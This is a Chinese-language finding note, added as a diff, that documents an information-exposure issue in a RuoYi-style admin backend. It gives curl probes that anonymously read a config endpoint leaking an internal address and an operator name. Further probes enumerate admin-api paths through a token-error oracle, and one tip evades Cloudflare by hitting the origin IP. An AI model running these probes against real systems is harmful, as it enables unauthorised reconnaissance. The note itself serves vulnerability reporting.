@@ -1,0 +1,43 @@
+# RuoYi 系 admin 后台匿名可读配置 + admin-api 面公网暴露（信息泄露/暴露面）
+
+## 前置条件
+- 目标为 RuoYi 系管理后台（前端 Vue SPA，API 走 /api/admin-api/**，另有 /api/proxy/** 匿名网关白名单）。
+- 无需任何凭据、Cookie、Token，匿名 GET 即可复现 ①；②③同样零凭据。
+
+## 请求/命令与判据
+
+### ① 匿名读后台配置（核心泄露点）
+```
+curl -sk "https://<admin域名>/api/proxy/media/download_url"
+```
+判据（命中）：HTTP 200，JSON `{"code":0,"msg":"操作成功","data":{"url":"<内网地址>","remark":"...","updater":"<运营用户名>","updateTime":"<时间>"}}`。
+- 泄露 AWS VPC 内网地址（如 http://172.31.x.x:22/）= 内网拓扑信息。
+- updater = 后台运营用户名，updateTime = 后台活跃时间（可用于判断同源后端与运营节奏）。
+
+### ② 双域同源后端判定（泄露面翻倍）
+对生产域名与测试域名各发一次 ①，逐字节 diff。
+判据：两域返回完全一致（同 url/remark/updater/updateTime，且 updateTime 近期）⇒ 同一源站后端 + 同一会话数据，测试后台（AWS 直连 IP，无 CDN）可作为生产同构副本/备用入口。
+
+### ③ admin-api 面公网可达（绕过 /api/proxy 白名单，直接 /api/admin-api/**）
+```
+curl -sk "https://<admin域名>/api/admin-api/auth/v1/user/login"        # 405 code:1 POST-only 端点存在
+curl -sk "https://<admin域名>/api/admin-api/auth/sso/login"            # 405 SSO 端点存在
+curl -sk "https://<admin域名>/api/admin-api/system/menu/getPermissionInfo"          # 无 token → code:10
+curl -sk -H "Authorization: Bearer junktoken" "https://<admin域名>/api/admin-api/system/menu/getPermissionInfo"  # → code:12
+```
+判据：
+- 405 {"code":1,"msg":"不支持的请求方式"} = POST-only 登录端点存在（不要继续 POST 凭据，红线）。
+- system/**（user/role/menu/dict/config/notice/getPermissionInfo/getAllOptions）无 token → 200 {"code":10,"msg":"login.token.invalid"}；带任意非空 token 头 → {"code":12,"msg":"login.token.expired"}。code:10/12 双态 oracle 可逐路径枚举 admin-api 面存在性（40+ 条路径已证可达）。
+- token 请求头是唯一凭据通道：cookie 无效、junk token 走服务端会话校验（不可离线伪造）⇒ 凭据必须走真实登录，离线绕过路线已证否。
+- SSO 链 redirectUri 参数为 open redirect 候选（可继续验证）。
+
+### ④ 前端 bundle 静态分析
+抓 admin SPA 主 JS bundle，grep 登录参数：`{loginEmail, password, recaptchaToken:"123456"}`。
+判据：recaptchaToken 硬编码常量 ⇒ reCAPTCHA 防护仅前端装饰嫌疑（后端是否校验未验证——禁提交真实凭据测试）。
+
+## 失败常见原因
+- 若两域 download_url 返回值分叉 ⇒ 同后端判断失效（只能算单域配置泄露）。
+- 若返回 401/403 ⇒ /api/proxy 白名单已收紧或加了鉴权。
+- code:12 不出现（junk token 也回 code:10）⇒ token 语义变化，oracle 失效。
+- Cloudflare 前置导致 curl 被挑战：换 UA 或走测试域直连源站 IP。
+- 红线：不对内网地址发起连接；不向登录端点提交任何真实/猜测凭据。
